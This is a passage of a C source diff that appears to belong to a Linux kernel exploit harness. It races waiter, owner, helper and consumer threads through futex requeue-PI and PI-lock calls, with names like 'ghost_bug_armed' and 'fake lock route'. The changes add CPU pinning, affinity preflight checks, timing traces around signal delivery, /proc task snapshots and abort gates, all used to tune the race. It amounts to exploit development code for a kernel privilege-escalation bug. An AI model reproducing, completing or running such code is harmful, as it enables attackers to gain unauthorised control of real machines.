   int consumer_cpu = RMG_PI_ROLE_CONSUMER_BASE_CPU;
-  int big_roles_ready = allowed_ret == 0 &&
+  int big_roles_ready = allowed_ret == 0 && post_reclaim_role_wait_pass &&
       rmg_diag_pi_select_big_roles(&allowed, before_trigger,
                                    &helper_cpu, &consumer_cpu);
+  int role_selection_pass = big_roles_ready;
+  int exact_pretrigger_guard_enabled = 0;
+  int exact_pretrigger_guard_pass = 1;
+#if defined(RMG_DIAG_PI_REQUIRE_HELPER4_CONSUMER5_BEFORE_TRIGGER) && \
+    RMG_DIAG_PI_REQUIRE_HELPER4_CONSUMER5_BEFORE_TRIGGER
+  if (before_trigger) {
+    exact_pretrigger_guard_enabled = 1;
+    exact_pretrigger_guard_pass = big_roles_ready &&
+        helper_cpu == 4 && consumer_cpu == 5;
+    if (!exact_pretrigger_guard_pass) {
+      pr_warning("RMG_PI_EXACT_PRETRIGGER_ROLE phase=%s helper=%d consumer=%d "
+                 "allowed=%016llx valid=0\n",
+                 phase, helper_cpu, consumer_cpu,
+                 rmg_diag_strict_affinity_mask64(&allowed));
+      big_roles_ready = 0;
+    }
+  }
+#endif
+#if RMG_DIAG_PI_REQUIRE_HELPER4_CONSUMER5 && \
+    RMG_DIAG_PI_REQUIRE_HELPER4_CONSUMER5 && \
+    RMG_DIAG_PI_REQUIRE_HELPER4_CONSUMER5_WAIT_MS > 0
+  int exact_waited_ms = 0;
+  while (!big_roles_ready && allowed_ret == 0 &&
+         exact_waited_ms < RMG_DIAG_PI_REQUIRE_HELPER4_CONSUMER5_WAIT_MS) {
+    usleep(100000);
+    exact_waited_ms += 100;
+    CPU_ZERO(&allowed);
+    errno = 0;
+    allowed_ret = sched_getaffinity(0, sizeof(allowed), &allowed);
+    allowed_errno = allowed_ret == 0 ? 0 : errno;
+    allowed_bits = allowed_ret == 0
+        ? rmg_diag_strict_affinity_mask64(&allowed) : 0;
+    if (allowed_ret == 0 && CPU_ISSET(4, &allowed) &&
+        CPU_ISSET(5, &allowed)) {
+      big_roles_ready = rmg_diag_pi_select_big_roles(
+          &allowed, before_trigger, &helper_cpu, &consumer_cpu);
+      role_selection_pass = big_roles_ready;
+    }
+  }
+  if (exact_waited_ms > 0)
+    pr_info("RMG_PI_EXACT_ROLE_WAIT phase=%s waited_ms=%d "
+            "allowed=%016llx pass=%d\n",
+            phase, exact_waited_ms, allowed_bits, big_roles_ready);
+#endif
+#if defined(RMG_DIAG_PI_REQUIRE_HELPER4_CONSUMER5_BEFORE_TRIGGER) && \
+    RMG_DIAG_PI_REQUIRE_HELPER4_CONSUMER5_BEFORE_TRIGGER
+  if (before_trigger && exact_pretrigger_guard_enabled)
+    exact_pretrigger_guard_pass = big_roles_ready &&
+        helper_cpu == 4 && consumer_cpu == 5;
+#endif
 #if RMG_DIAG_PI_DYNAMIC_BIG_ROLES || RMG_PI_DYNAMIC_ROLE_PLACEMENT
   if (allowed_ret != 0) {
     helper_cpu = -1;
@@ -456,26 +1079,107 @@ static int rmg_diag_pi_role_preflight(int before_trigger) {
   errno = 0;
   int restored_ret = sched_getaffinity(0, sizeof(restored), &restored);
   int restored_errno = restored_ret == 0 ? 0 : errno;
-  int restored_matches = restore_ret == 0 && restored_ret == 0;
-  if (restored_matches) {
+  int restored_mask_matches = restore_ret == 0 && restored_ret == 0;
+  if (restored_mask_matches) {
     for (int cpu = 0; cpu < CPU_SETSIZE; cpu++) {
       if (CPU_ISSET(cpu, &inherited) != CPU_ISSET(cpu, &restored)) {
-        restored_matches = 0;
+        restored_mask_matches = 0;
         break;
       }
     }
   }
   unsigned long long restored_bits = restored_ret == 0
       ? rmg_diag_strict_affinity_mask64(&restored) : 0;
+  int selected_roles_in_allowed_mask = allowed_ret == 0;
+#if RMG_DIAG_STRICT_ROLE_PLACEMENT
+  const int restore_role_cpus[] = {
+      RMG_PI_ROLE_WAITER_CPU, helper_cpu, consumer_cpu,
+      RMG_DIAG_COW_OBSERVER_CPU};
+  const int restore_role_used[] = {
+      1, 1, 1, !RMG_PI_DYNAMIC_ROLE_PLACEMENT};
+  for (size_t i = 0;
+       i < sizeof(restore_role_cpus) / sizeof(restore_role_cpus[0]); i++) {
+    int role_cpu = restore_role_cpus[i];
+    if (!restore_role_used[i])
+      continue;
+    if (role_cpu < 0 || role_cpu >= CPU_SETSIZE ||
+        !CPU_ISSET(role_cpu, &allowed)) {
+      selected_roles_in_allowed_mask = 0;
+      break;
+    }
+  }
+#if defined(RMG_DIAG_PASSIVE_COW_HELPER_CORE) && \
+    RMG_DIAG_PASSIVE_COW_HELPER_CORE >= 0
+  if (RMG_DIAG_PASSIVE_COW_HELPER_CORE >= CPU_SETSIZE ||
+      !CPU_ISSET(RMG_DIAG_PASSIVE_COW_HELPER_CORE, &allowed))
+    selected_roles_in_allowed_mask = 0;
+#endif
+#else
+  selected_roles_in_allowed_mask = 0;
+#endif
+  int restored_mask_subset_allowed = allowed_ret == 0 && restored_ret == 0;
+  if (restored_mask_subset_allowed) {
+    for (int cpu = 0; cpu < CPU_SETSIZE; cpu++) {
+      if (CPU_ISSET(cpu, &restored) && !CPU_ISSET(cpu, &allowed)) {
+        restored_mask_subset_allowed = 0;
+        break;
+      }
+    }
+  }
+  int restored_matches = restored_mask_matches;
+#if RMG_DIAG_PI_ALLOW_ROLE_MASK_RESTORE_DRIFT
+  restored_matches = restore_ret == 0 && restored_ret == 0 &&
+                     restored_mask_subset_allowed &&
+                     selected_roles_in_allowed_mask;
+  if (restored_matches && !restored_mask_matches) {
+    pr_warning("strict PI affinity mask changed inherited=%016llx "
+               "restored=%016llx; accepting because selected roles "
+               "remain available and the restored mask is a subset of "
+               "the widened allowed mask\n",
+               inherited_bits, restored_bits);
+  }
+#endif
   int passed = allowed_ret == 0 && roles_allowed && role_tests_passed &&
                restored_matches;
-  pr_info("RMG_PI_CPU_PREFLIGHT inherited=%016llx allowed=%016llx "
+  int waiter_allowed = allowed_ret == 0 && RMG_PI_ROLE_WAITER_CPU >= 0 &&
+      RMG_PI_ROLE_WAITER_CPU < CPU_SETSIZE &&
+      CPU_ISSET(RMG_PI_ROLE_WAITER_CPU, &allowed);
+  int observer_allowed = allowed_ret == 0 &&
+      RMG_DIAG_COW_OBSERVER_CPU >= 0 &&
+      RMG_DIAG_COW_OBSERVER_CPU < CPU_SETSIZE &&
+      CPU_ISSET(RMG_DIAG_COW_OBSERVER_CPU, &allowed);
+  int helper_allowed = allowed_ret == 0 && helper_cpu >= 0 &&
+      helper_cpu < CPU_SETSIZE && CPU_ISSET(helper_cpu, &allowed);
+  int consumer_allowed = allowed_ret == 0 && consumer_cpu >= 0 &&
+      consumer_cpu < CPU_SETSIZE && CPU_ISSET(consumer_cpu, &allowed);
+  pr_info("RMG_PI_ROLE_SNAPSHOT phase=%s before_trigger=%d "
+          "inherited=%016llx allowed=%016llx allowed_result=%d/%d "
+          "waiter_cpu=%d waiter_allowed=%d observer_cpu=%d "
+          "observer_used=%d observer_allowed=%d helper_cpu=%d "
+          "helper_allowed=%d consumer_cpu=%d consumer_allowed=%d "
+          "selector_pass=%d exact_pretrigger_guard=%d/%d "
+          "guarded_ready=%d post_reclaim_wait_ms=%d "
+          "post_reclaim_wait_pass=%d roles_allowed=%d pin_tests=%d "
+          "restore_match=%d pass=%d\n",
+          phase, before_trigger, inherited_bits, allowed_bits, allowed_ret,
+          allowed_errno, RMG_PI_ROLE_WAITER_CPU, waiter_allowed,
+          RMG_DIAG_COW_OBSERVER_CPU, !RMG_PI_DYNAMIC_ROLE_PLACEMENT,
+          observer_allowed, helper_cpu, helper_allowed, consumer_cpu,
+          consumer_allowed, role_selection_pass,
+          exact_pretrigger_guard_enabled, exact_pretrigger_guard_pass,
+          big_roles_ready, post_reclaim_role_waited_ms,
+          post_reclaim_role_wait_pass, roles_allowed, role_tests_passed,
+          restored_matches, passed);
+  pr_info("RMG_PI_CPU_PREFLIGHT phase=%s inherited=%016llx allowed=%016llx "
           "allowed_errno=%d roles_allowed=%d role_tests=%d "
-          "restore=%d/%d verify=%d/%d restored=%016llx match=%d "
-          "pass=%d\n",
-          inherited_bits, allowed_bits, allowed_errno, roles_allowed,
+          "restore=%d/%d verify=%d/%d restored=%016llx "
+          "mask_match=%d restored_subset_allowed=%d "
+          "roles_in_allowed=%d accepted=%d pass=%d\n",
+          phase, inherited_bits, allowed_bits, allowed_errno, roles_allowed,
           role_tests_passed, restore_ret, restore_errno, restored_ret,
-          restored_errno, restored_bits, restored_matches, passed);
+          restored_errno, restored_bits, restored_mask_matches,
+          restored_mask_subset_allowed, selected_roles_in_allowed_mask,
+          restored_matches, passed);
   return passed;
 }
 #endif
@@ -565,21 +1269,119 @@ void *sanitize_holder_thread(void *arg __attribute__((unused))) {
 atomic_int route_in_handler;
 atomic_int ghost_bug_armed;
 atomic_int waiter_futex_returned;
+#if RMG_DIAG_PI_PRE_CMP_MASK_GATE
+static atomic_int route_pre_cmp_abort;
+#endif
+
+#if RMG_DIAG_PI_CMP_TIMING_TRACE
+static atomic_llong rmg_diag_pi_cmp_return_us;
+static atomic_llong rmg_diag_pi_post_snapshot_start_us;
+static atomic_llong rmg_diag_pi_post_snapshot_end_us;
+static atomic_llong rmg_diag_pi_tgkill_before_us;
+static atomic_llong rmg_diag_pi_tgkill_after_us;
+static atomic_llong rmg_diag_pi_signal_handler_entry_us;
+static atomic_llong rmg_diag_pi_readiness_route_entry_us;
+static atomic_llong rmg_diag_pi_readiness_route_exit_us;
+static atomic_int rmg_diag_pi_handler_waiter_returned;
+static atomic_int rmg_diag_pi_handler_ghost_armed;
+
+static long long rmg_diag_pi_timing_now_us(void) {
+  struct timespec ts;
+  if (clock_gettime(CLOCK_MONOTONIC, &ts) != 0)
+    return 0;
+  return (long long)ts.tv_sec * 1000000LL + ts.tv_nsec / 1000LL;
+}
+
+static long long rmg_diag_pi_timing_delta(long long end_us,
+                                          long long start_us) {
+  return end_us > 0 && start_us > 0 ? end_us - start_us : -1;
+}
+
+static void rmg_diag_pi_timing_reset(void) {
+  atomic_store(&rmg_diag_pi_cmp_return_us, 0);
+  atomic_store(&rmg_diag_pi_post_snapshot_start_us, 0);
+  atomic_store(&rmg_diag_pi_post_snapshot_end_us, 0);
+  atomic_store(&rmg_diag_pi_tgkill_before_us, 0);
+  atomic_store(&rmg_diag_pi_tgkill_after_us, 0);
+  atomic_store(&rmg_diag_pi_signal_handler_entry_us, 0);
+  atomic_store(&rmg_diag_pi_readiness_route_entry_us, 0);
+  atomic_store(&rmg_diag_pi_readiness_route_exit_us, 0);
+  atomic_store(&rmg_diag_pi_handler_waiter_returned, -1);
+  atomic_store(&rmg_diag_pi_handler_ghost_armed, -1);
+}
+
+static void rmg_diag_pi_timing_log(void) {
+  long long cmp_return_us = atomic_load(&rmg_diag_pi_cmp_return_us);
+  long long snapshot_start_us =
+      atomic_load(&rmg_diag_pi_post_snapshot_start_us);
+  long long snapshot_end_us =
+      atomic_load(&rmg_diag_pi_post_snapshot_end_us);
+  long long tgkill_before_us = atomic_load(&rmg_diag_pi_tgkill_before_us);
+  long long tgkill_after_us = atomic_load(&rmg_diag_pi_tgkill_after_us);
+  long long handler_entry_us =
+      atomic_load(&rmg_diag_pi_signal_handler_entry_us);
+  long long route_entry_us =
+      atomic_load(&rmg_diag_pi_readiness_route_entry_us);
+  long long route_exit_us =
+      atomic_load(&rmg_diag_pi_readiness_route_exit_us);
+
+  pr_info("RMG_PI_TIMING raw cmp_return_us=%lld post_snapshot_start_us=%lld "
+          "post_snapshot_end_us=%lld tgkill_before_us=%lld "
+          "tgkill_after_us=%lld handler_entry_us=%lld "
+          "route_entry_us=%lld route_exit_us=%lld "
+          "handler_waiter_returned=%d handler_ghost_armed=%d\n",
+          cmp_return_us, snapshot_start_us, snapshot_end_us,
+          tgkill_before_us, tgkill_after_us, handler_entry_us,
+          route_entry_us, route_exit_us,
+          atomic_load(&rmg_diag_pi_handler_waiter_returned),
+          atomic_load(&rmg_diag_pi_handler_ghost_armed));
+  pr_info("RMG_PI_TIMING delta cmp_to_snapshot_start_us=%lld "
+          "snapshot_duration_us=%lld snapshot_end_to_tgkill_us=%lld "
+          "cmp_to_tgkill_us=%lld tgkill_call_us=%lld "
+          "tgkill_start_to_handler_us=%lld tgkill_return_to_handler_us=%lld "
+          "handler_to_route_us=%lld route_duration_us=%lld\n",
+          rmg_diag_pi_timing_delta(snapshot_start_us, cmp_return_us),
+          rmg_diag_pi_timing_delta(snapshot_end_us, snapshot_start_us),
+          rmg_diag_pi_timing_delta(tgkill_before_us, snapshot_end_us),
+          rmg_diag_pi_timing_delta(tgkill_before_us, cmp_return_us),
+          rmg_diag_pi_timing_delta(tgkill_after_us, tgkill_before_us),
+          rmg_diag_pi_timing_delta(handler_entry_us, tgkill_before_us),
+          rmg_diag_pi_timing_delta(handler_entry_us, tgkill_after_us),
+          rmg_diag_pi_timing_delta(route_entry_us, handler_entry_us),
+          rmg_diag_pi_timing_delta(route_exit_us, route_entry_us));
+}
+#endif
 
 static void noop_signal_handler(int sig) { (void)sig; }
 
 static void ghost_usr1_handler(int sig) {
   (void)sig;
+#if RMG_DIAG_PI_CMP_TIMING_TRACE
+  atomic_store_explicit(&rmg_diag_pi_signal_handler_entry_us,
+                        rmg_diag_pi_timing_now_us(), memory_order_release);
+#endif
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
   rmg_diag_checkpoint("readiness-signal-handler-entry",
                       (unsigned long long)syscall(SYS_gettid),
                       (unsigned long long)atomic_load(&waiter_tid));
 #endif
-  if (atomic_load(&waiter_futex_returned))
+  int waiter_returned = atomic_load(&waiter_futex_returned);
+  int bug_armed = atomic_load(&ghost_bug_armed);
+#if RMG_DIAG_PI_CMP_TIMING_TRACE
+  atomic_store_explicit(&rmg_diag_pi_handler_waiter_returned,
+                        waiter_returned, memory_order_release);
+  atomic_store_explicit(&rmg_diag_pi_handler_ghost_armed,
+                        bug_armed, memory_order_release);
+#endif
+  if (waiter_returned)
     return;
-  if (!atomic_load(&ghost_bug_armed))
+  if (!bug_armed)
     return;
   atomic_store(&route_in_handler, 1);
+#if RMG_DIAG_PI_CMP_TIMING_TRACE
+  atomic_store_explicit(&rmg_diag_pi_readiness_route_entry_us,
+                        rmg_diag_pi_timing_now_us(), memory_order_release);
+#endif
   {
     static const char go[] = "[HANDLER] overlay route start\n";
     syscall(SYS_write, 2, go, sizeof(go) - 1);
@@ -588,6 +1390,10 @@ static void ghost_usr1_handler(int sig) {
     do_readiness_pause_route();
   else
     do_pselect_fake_lock_route();
+#if RMG_DIAG_PI_CMP_TIMING_TRACE
+  atomic_store_explicit(&rmg_diag_pi_readiness_route_exit_us,
+                        rmg_diag_pi_timing_now_us(), memory_order_release);
+#endif
   {
     static const char done[] = "[HANDLER] overlay route done\n";
     syscall(SYS_write, 2, done, sizeof(done) - 1);
@@ -598,6 +1404,25 @@ void *waiter_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
 #if RMG_DIAG_STRICT_ROLE_PLACEMENT
   int selected_core = RMG_PI_ROLE_WAITER_CPU;
+  int pin_ok = rmg_diag_pin_exact_cpu(selected_core, "waiter");
+  int pin_errno = pin_ok ? 0 : (errno ? errno : EINVAL);
+  atomic_store(&route_waiter_core, pin_ok ? selected_core : -1);
+  atomic_store(&route_waiter_pin_errno, pin_errno);
+  atomic_store_explicit(&route_waiter_pin_ready, 1, memory_order_release);
+#if RMG_DIAG_THREAD_AFFINITY_TRACE
+  rmg_diag_thread_affinity_snapshot("route_waiter_pin_result", 0,
+                                    selected_core, pin_ok ? selected_core : -1,
+                                    pin_errno);
+#endif
+  if (!pin_ok) {
+    rmg_diag_record_placement_error(pin_errno);
+    return NULL;
+  }
+#elif RMG_DIAG_PI_WAITER_PIN_EXACT
+  int selected_core = atomic_load_explicit(&rmg_diag_pi_exact_waiter_cpu,
+                                           memory_order_acquire);
+  if (selected_core < 0)
+    selected_core = CORE;
   int pin_ok = rmg_diag_pin_exact_cpu(selected_core, "waiter");
   int pin_errno = pin_ok ? 0 : (errno ? errno : EINVAL);
   atomic_store(&route_waiter_core, pin_ok ? selected_core : -1);
@@ -614,6 +1439,11 @@ void *waiter_thread(void *arg __attribute__((unused))) {
 #endif
   int selected_core = pin_to_core_ex(requested_core, -1);
   atomic_store(&route_waiter_core, selected_core);
+#if RMG_DIAG_THREAD_AFFINITY_TRACE
+  int pin_errno = selected_core == requested_core ? 0 : EINVAL;
+  rmg_diag_thread_affinity_snapshot("route_waiter_pin_result", 0,
+                                    requested_core, selected_core, pin_errno);
+#endif
 #if RMG_DIAG_WAITER_CORE >= 0
   pr_info("RMG_DIAG_WAITER_PIN requested=%d selected=%d sched_cpu=%d\n",
           requested_core, selected_core, sched_getcpu());
@@ -643,10 +1473,43 @@ void *waiter_thread(void *arg __attribute__((unused))) {
   timeout.tv_sec += ROUTE_WAIT_SECONDS;
 
   atomic_store(&waiter_waiting, 1);
+#if RMG_DIAG_THREAD_AFFINITY_TRACE
+  rmg_diag_thread_affinity_snapshot("route_waiter_pre_futex", 0, -1,
+                                    atomic_load(&route_waiter_core),
+                                    atomic_load(&route_waiter_pin_errno));
+#endif
   futex_op(&f_wait, FUTEX_WAIT_REQUEUE_PI, 0, &timeout, &f_pi_target, 0);
   atomic_store(&waiter_futex_returned, 1);
 
-  if (!atomic_load(&route_in_handler)) {
+  int pre_cmp_abort = 0;
+#if RMG_DIAG_PI_PRE_CMP_MASK_GATE
+  pre_cmp_abort = atomic_load_explicit(&route_pre_cmp_abort,
+                                       memory_order_acquire);
+  if (pre_cmp_abort) {
+    pr_info("pre-CMP gate abort: waiter returned without entering the "
+            "readiness route\n");
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+    rmg_diag_checkpoint("pi-pre-cmp-waiter-aborted", atomic_load(&waiter_tid),
+                        sched_getcpu());
+#endif
+  }
+#endif
+#if RMG_DIAG_PI_ABORT_ON_EDEADLK
+  int pi_cycle_abort = atomic_load_explicit(&route_pi_cycle_abort,
+                                             memory_order_acquire);
+  if (pi_cycle_abort) {
+    pr_info("EDEADLK route abort: skipping readiness overlay after futex wait\n");
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+    rmg_diag_checkpoint("pi-ededlk-readiness-abort", atomic_load(&waiter_tid),
+                        sched_getcpu());
+#endif
+  }
+#endif
+  if (!pre_cmp_abort
+#if RMG_DIAG_PI_ABORT_ON_EDEADLK
+      && !pi_cycle_abort
+#endif
+      && !atomic_load(&route_in_handler)) {
     if (getenv("READINESS_PAUSE"))
       do_readiness_pause_route();
     else
@@ -764,14 +1627,69 @@ void *owner_thread(void *arg __attribute__((unused))) {
   atomic_store(&owner_started, 1);
 #if RMG_DIAG_PI_FUTEX_CALL_TRACE
   int owner_tid = (int)syscall(SYS_gettid);
+#if RMG_DIAG_PI_SKIP_OWNER_CHAIN_LOCK
+  pr_info("pi-futex call=owner-chain phase=skip tid=%d uaddr=%p\n",
+          owner_tid, (void *)&f_pi_chain);
+#else
   pr_info("pi-futex call=owner-chain phase=enter tid=%d uaddr=%p\n",
           owner_tid, (void *)&f_pi_chain);
+#endif
 #if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  cpu_set_t owner_affinity;
+  CPU_ZERO(&owner_affinity);
+  errno = 0;
+  int owner_affinity_ret =
+      sched_getaffinity(0, sizeof(owner_affinity), &owner_affinity);
+  int owner_affinity_errno = owner_affinity_ret == 0 ? 0 : errno;
+  unsigned long long owner_affinity_mask = 0;
+  if (owner_affinity_ret == 0) {
+    for (int cpu = 0; cpu < 64 && cpu < CPU_SETSIZE; cpu++) {
+      if (CPU_ISSET(cpu, &owner_affinity))
+        owner_affinity_mask |= 1ULL << cpu;
+    }
+  }
+  errno = 0;
+  int owner_current_cpu = sched_getcpu();
+  int owner_cpu_errno = owner_current_cpu < 0 ? errno : 0;
+  int owner_expected_waiter_cpu = atomic_load(&route_waiter_core);
+  char owner_context[192];
+#if RMG_DIAG_PI_SKIP_OWNER_CHAIN_LOCK
+  snprintf(owner_context, sizeof(owner_context),
+           "call=owner-chain,op=FUTEX_LOCK_PI,phase=skipped,cpu=%d,"
+           "cpu_errno=%d,affinity=%d/%d,mask=%016llx,waiter_cpu=%d",
+           owner_current_cpu, owner_cpu_errno, owner_affinity_ret,
+           owner_affinity_errno, owner_affinity_mask,
+           owner_expected_waiter_cpu);
+  rmg_diag_checkpoint_text(
+      "pi-futex-owner-skip-context", owner_tid,
+      (unsigned long long)(uintptr_t)&f_pi_chain,
+      owner_context);
+#else
+  snprintf(owner_context, sizeof(owner_context),
+           "call=owner-chain,op=FUTEX_LOCK_PI,phase=enter,cpu=%d,"
+           "cpu_errno=%d,affinity=%d/%d,mask=%016llx,waiter_cpu=%d",
+           owner_current_cpu, owner_cpu_errno, owner_affinity_ret,
+           owner_affinity_errno, owner_affinity_mask,
+           owner_expected_waiter_cpu);
   rmg_diag_checkpoint_text(
       "pi-futex-owner-enter", owner_tid,
       (unsigned long long)(uintptr_t)&f_pi_chain,
-      "call=owner-chain,op=FUTEX_LOCK_PI,phase=enter");
+      owner_context);
 #endif
+#endif
+#endif
+
+#if RMG_DIAG_PI_SKIP_OWNER_CHAIN_LOCK
+  pr_warning("diagnostic skip-owner-chain is active; FUTEX_LOCK_PI on "
+             "f_pi_chain is not issued\n");
+#if defined(RMG_DIAG_DURABLE_LOG) && RMG_DIAG_DURABLE_LOG
+  rmg_diag_checkpoint_text(
+      "pi-owner-chain-lock-skipped", owner_tid,
+      (unsigned long long)(uintptr_t)&f_pi_chain,
+      "call=owner-chain,op=FUTEX_LOCK_PI,issued=0");
+#endif
+#else
+#if RMG_DIAG_PI_FUTEX_CALL_TRACE
   errno = 0;
   long chain_ret = futex_op(&f_pi_chain, FUTEX_LOCK_PI, 0, NULL, NULL, 0);
   int chain_errno = errno;
@@ -786,6 +1704,7 @@ void *owner_thread(void *arg __attribute__((unused))) {
 #else
   futex_op(&f_pi_chain, FUTEX_LOCK_PI, 0, NULL, NULL, 0);
 #endif
+#endif
   atomic_store(&owner_chain_done, 1);
 
   for (;;) {
@@ -795,7 +1714,9 @@ void *owner_thread(void *arg __attribute__((unused))) {
 
 void *consumer_thread(void *arg __attribute__((unused))) {
   disable_rseq_for_thread();
-#if RMG_PI_DYNAMIC_ROLE_PLACEMENT
+#if RMG_PI_DYNAMIC_ROLE_PLACEMENT || \
+    (defined(RMG_DIAG_COW_CONSUMER_STATE_TRACE) && \
+     RMG_DIAG_COW_CONSUMER_STATE_TRACE)
   atomic_store_explicit(&route_consumer_tid, (int)syscall(SYS_gettid),
                         memory_order_release);
 #endif
@@ -837,7 +1758,15 @@ void *consumer_thread(void *arg __attribute__((unused))) {
   pin_to_core_ex(RMG_DIAG_CONSUMER_CORE,
                  atomic_load(&route_waiter_core));
 #endif
+#if RMG_DIAG_THREAD_AFFINITY_TRACE
+  rmg_diag_thread_affinity_snapshot("route_consumer_ready", 0,
+                                    RMG_DIAG_CONSUMER_CORE, -1, 0);
+#endif
 
+#if defined(RMG_DIAG_COW_NO_SCHED_SETATTR) && \
+    RMG_DIAG_COW_NO_SCHED_SETATTR
+  pr_info("consumer baseline self-sched_setattr skipped by COW-only guard\n");
+#else
   {
     int self = (int)syscall(SYS_gettid);
     struct timespec b0;
@@ -849,6 +1778,7 @@ void *consumer_thread(void *arg __attribute__((unused))) {
                         (b1.tv_nsec - b0.tv_nsec) / 1000LL;
     pr_info("consumer baseline self-sched_setattr us=%lld\n", base_us);
   }
+#endif
 
   int seen = 0;
 
@@ -877,6 +1807,12 @@ void *consumer_thread(void *arg __attribute__((unused))) {
             atomic_load(&punch_consume_go) != seq) {
           break;
         }
+#if defined(RMG_DIAG_COW_NO_SCHED_SETATTR) && \
+    RMG_DIAG_COW_NO_SCHED_SETATTR
+        pr_info("consumer sched_setattr suppressed by COW-only guard\n");
+        atomic_store(&punch_consume_go, 0);
+        break;
+#else
         atomic_fetch_add(&consumer_calls, 1);
         errno = 0;
         int nice = atomic_load(&consumer_nice_val) + 7;
@@ -917,6 +1853,7 @@ void *consumer_thread(void *arg __attribute__((unused))) {
           }
           break;
         }
+#endif
       }
     }
   }
@@ -940,7 +1877,13 @@ void reset_main_route_state(void) {
   atomic_store(&sanitize_ready, 0);
   atomic_store(&owner_started, 0);
   atomic_store(&owner_chain_done, 0);
+#if RMG_DIAG_PI_ABORT_ON_EDEADLK
+  atomic_store(&route_pi_cycle_abort, 0);
+#endif
   atomic_store(&route_done, 0);
+#if RMG_DIAG_PI_PRE_CMP_MASK_GATE
+  atomic_store(&route_pre_cmp_abort, 0);
+#endif
   atomic_store(&waiter_tid, 0);
   atomic_store(&punch_consume_go, 0);
   atomic_store(&punch_consume_stop, 0);
@@ -953,6 +1896,394 @@ void reset_main_route_state(void) {
   cfi_last_step = 0;
   cfi_last_errno = 0;
 }
+
+#if RMG_DIAG_PI_CMP_CYCLE_TRACE
+static int rmg_diag_pi_read_task_text(int tid, const char *leaf, char *out,
+                                      size_t out_size) {
+  if (out_size == 0)
+    return EINVAL;
+  out[0] = '\0';
+  if (tid <= 0)
+    return ESRCH;
+
+  char path[96];
+  int path_len = snprintf(path, sizeof(path), "/proc/self/task/%d/%s",
+                          tid, leaf);
+  if (path_len < 0 || (size_t)path_len >= sizeof(path))
+    return EOVERFLOW;
+
+  int fd = open(path, O_RDONLY | O_CLOEXEC);
+  if (fd < 0) {
+    int saved_errno = errno ? errno : EIO;
+    snprintf(out, out_size, "<open:%d>", saved_errno);
+    return saved_errno;
+  }
+
+  ssize_t len = read(fd, out, out_size - 1);
+  int saved_errno = len < 0 ? (errno ? errno : EIO) : 0;
+  close(fd);
+  if (len < 0) {
+    snprintf(out, out_size, "<read:%d>", saved_errno);
+    return saved_errno;
+  }
+  out[len] = '\0';
+  for (ssize_t i = 0; i < len; i++) {
+    if (out[i] == '\n' || out[i] == '\r')
+      out[i] = ' ';
+  }
+  return 0;
+}
+
+static void rmg_diag_pi_cmp_cycle_snapshot(const char *phase, long cmp_ret,
+                                           int cmp_errno) {
+  int waiter = atomic_load_explicit(&waiter_tid, memory_order_acquire);
+  int owner = atomic_load_explicit(&pi_owner_tid, memory_order_acquire);
+  int self = (int)syscall(SYS_gettid);
+  char waiter_syscall[144];
+  char waiter_wchan[96];
+  char owner_syscall[144];
+  char owner_wchan[96];
+  int waiter_syscall_errno =
+      rmg_diag_pi_read_task_text(waiter, "syscall", waiter_syscall,
+                                 sizeof(waiter_syscall));
+  int waiter_wchan_errno =
+      rmg_diag_pi_read_task_text(waiter, "wchan", waiter_wchan,
+                                 sizeof(waiter_wchan));
+  int owner_syscall_errno =
+      rmg_diag_pi_read_task_text(owner, "syscall", owner_syscall,
+                                 sizeof(owner_syscall));
+  int owner_wchan_errno =
+      rmg_diag_pi_read_task_text(owner, "wchan", owner_wchan,
+                                 sizeof(owner_wchan));
+  uint32_t source_word = __atomic_load_n(&f_wait, __ATOMIC_ACQUIRE);
+  uint32_t target_word = __atomic_load_n(&f_pi_target, __ATOMIC_ACQUIRE);
+  uint32_t chain_word = __atomic_load_n(&f_pi_chain, __ATOMIC_ACQUIRE);
+  uint32_t sanitize_word = __atomic_load_n(&f_pi_sanitize, __ATOMIC_ACQUIRE);
+  int waiter_is_waiting = atomic_load_explicit(&waiter_waiting,
+                                                memory_order_acquire);
+  int owner_is_started = atomic_load_explicit(&owner_started,
+                                               memory_order_acquire);
+  int owner_chain_done_value = atomic_load_explicit(&owner_chain_done,
+                                                    memory_order_acquire);
+  int cpu = sched_getcpu();
+
+  pr_info("PI_CMP_CYCLE phase=%s cmp=%ld/%d self=%d cpu=%d waiter=%d "
+          "owner=%d waiter_waiting=%d owner_started=%d owner_chain_done=%d "
+          "f_wait=%08x f_pi_target=%08x f_pi_chain=%08x f_pi_sanitize=%08x "
+          "waiter_syscall=%d:%s waiter_wchan=%d:%s "
+          "owner_syscall=%d:%s owner_wchan=%d:%s\n",
+          phase, cmp_ret, cmp_errno, self, cpu, waiter, owner,
+          waiter_is_waiting, owner_is_started, owner_chain_done_value,
+          source_word, target_word, chain_word, sanitize_word,
+          waiter_syscall_errno, waiter_syscall, waiter_wchan_errno,
+          waiter_wchan, owner_syscall_errno, owner_syscall,
+          owner_wchan_errno, owner_wchan);
+
+  /* util.c caps durable checkpoint text at 255 bytes. Keep the durable
+   * record focused on the owner phase: owner_started/owner_chain_done mark
+   * the owner's start/completion state, while os/ow preserve a syscall
+   * prefix and the full rt_mutex_wait_proxy_lock WCHAN. Full waiter and owner
+   * strings remain in the verbose log line above. */
+  char detail[256];
+  snprintf(detail, sizeof(detail),
+           "ph=%.4s cmp=%ld/%d self=%d cpu=%d wait=%d start=%d done=%d "
+           "fw=%08x target=%08x chain=%08x san=%08x "
+           "os_e=%d:%.64s ow_e=%d:%.48s",
+           phase, cmp_ret, cmp_errno, self, cpu, waiter_is_waiting,
+           owner_is_started, owner_chain_done_value, source_word,
+           target_word, chain_word, sanitize_word, owner_syscall_errno,
+           owner_syscall, owner_wchan_errno, owner_wchan);
+  rmg_diag_checkpoint_text_force("pi-cmp-cycle-state",
+                                 (unsigned long long)(unsigned int)waiter,
+                                 (unsigned long long)(unsigned int)owner,
+                                 detail);
+}
+#endif
+
+#if RMG_DIAG_PI_PRE_CMP_MASK_GATE
+static int rmg_diag_pi_pre_cmp_affinity_gate(
+    int waiter_cpu, int helper_cpu,
+    unsigned long long *allowed_bits_out) {
+  cpu_set_t inherited, all_cpus, allowed, restored;
+  CPU_ZERO(&inherited);
+  memset(&all_cpus, 0xff, sizeof(all_cpus));
+  CPU_ZERO(&allowed);
